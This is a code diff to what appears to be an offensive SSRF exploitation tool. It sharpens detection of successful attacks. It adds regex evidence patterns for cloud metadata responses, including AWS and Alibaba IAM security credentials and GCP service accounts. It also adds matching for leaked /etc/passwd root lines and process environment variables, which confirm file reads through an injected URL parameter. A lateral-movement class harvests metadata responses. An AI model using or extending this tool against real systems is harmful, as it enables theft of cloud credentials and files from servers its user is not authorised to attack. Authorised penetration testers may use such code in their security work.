@@ -24,9 +24,11 @@ SSRF_EXPLOIT_URLS = [
 ]
 
 CLOUD_EVIDENCE = {
-    "aws": [r"ami-id", r"instance-id", r"security-credentials", r"AWS_"],
-    "gcp": [r"google", r"computeMetadata"],
-    "azure": [r"azure", r"vmId", r"osType"],
+    "aws": [r"ami-id", r"instance-id", r"security-credentials", r"iam/", r"AWS_"],
+    "gcp": [r"computeMetadata", r"metadata\.google\.internal", r"service-accounts", r"project-id"],
+    "azure": [r"vmId", r"osType", r"subscriptionId", r"resourceGroupName", r"azure\.com"],
+    "do": [r"droplet_id", r"vendor_data", r"digitalocean", r"public_keys"],
+    "alibaba": [r"region-id", r"zone-id", r"ram/security-credentials", r"100\.100\.100\.200"],
 }
 
 CLOUD_META = {
@@ -74,6 +76,30 @@ def _build_url(url: str, param: str, target: str) -> str:
     return f"{url}{sep}{param}={target}"
 
 
+def _cloud_matches(text: str) -> List[str]:
+    if not text:
+        return []
+    matched = []
+    for cloud, patterns in CLOUD_EVIDENCE.items():
+        if any(re.search(pat, text, re.IGNORECASE) for pat in patterns):
+            matched.append(cloud)
+    return matched
+
+
+def _file_read_evidence(target: str, text: str) -> Optional[str]:
+    if not text:
+        return None
+    if "passwd" in target:
+        match = re.search(r"root:[^:\r\n]*:0:0:[^\r\n]*", text)
+        return match.group(0)[:120] if match else None
+    if "environ" in target:
+        match = re.search(
+            r"(?:^|[\x00\r\n])(?:PATH|DOCUMENT_ROOT|HTTP_USER_AGENT|HOME)=[^\x00\r\n]*", text
+        )
+        return match.group(0) if match else None
+    return None
+
+
 def check_file_read(url: str, param: str, sess=None, timeout=10.0) -> list:
     if sess is None:
         sess = requests.Session()
@@ -84,9 +110,15 @@ def check_file_read(url: str, param: str, sess=None, timeout=10.0) -> list:
             continue
         try:
             r = sess.get(_build_url(url, param, target), timeout=timeout)
-            if len(r.text) > 50:
+            evidence = _file_read_evidence(target, r.text or "")
+            if evidence:
                 results.append(
-                    {"target": target[:30], "size": len(r.text), "preview": r.text[:100]}
+                    {
+                        "target": target[:30],
+                        "size": len(r.text),
+                        "preview": r.text[:100],
+                        "evidence": evidence,
+                    }
                 )
         except Exception as e:
             logger.debug("file_read %s: %s", target[:20], e)
@@ -103,16 +135,12 @@ def check_cloud_metadata(url: str, param: str, sess=None, timeout=10.0) -> Dict:
             continue
         try:
             r = sess.get(_build_url(url, param, target), timeout=timeout)
-            if len(r.text) > 20:
-                for cloud, patterns in CLOUD_EVIDENCE.items():
-                    for pat in patterns:
-                        if re.search(pat, r.text, re.IGNORECASE):
-                            result[cloud] = {
-                                "url": target[:30],
-                                "size": len(r.text),
-                                "preview": r.text[:150],
-                            }
-                            break
+            for cloud in _cloud_matches(r.text or ""):
+                result[cloud] = {
+                    "url": target[:30],
+                    "size": len(r.text),
+                    "preview": r.text[:150],
+                }
         except Exception as e:
             logger.debug("cloud_meta %s: %s", target[:20], e)
     return result
@@ -356,10 +384,13 @@ class SSRFLateral:
             for meta_url in CLOUD_META[cloud]:
                 try:
                     r = self.sess.get(_build_url(url, param, meta_url), timeout=self.timeout)
-                    if len(r.text) > 20:
-                        if cloud not in result["cloud_metadata"]:
-                            result["cloud_metadata"][cloud] = {}
-                        result["cloud_metadata"][cloud][meta_url[:50]] = r.text[:200]
+                    matched = _cloud_matches(r.text or "")
+                    if not matched:
+                        continue
+                    for matched_cloud in matched:
+                        result["cloud_metadata"].setdefault(matched_cloud, {})[meta_url[:50]] = (
+                            r.text[:200]
+                        )
                 except Exception as e:
                     logger.debug("cloud meta %s: %s", meta_url[:40], e)
         return result
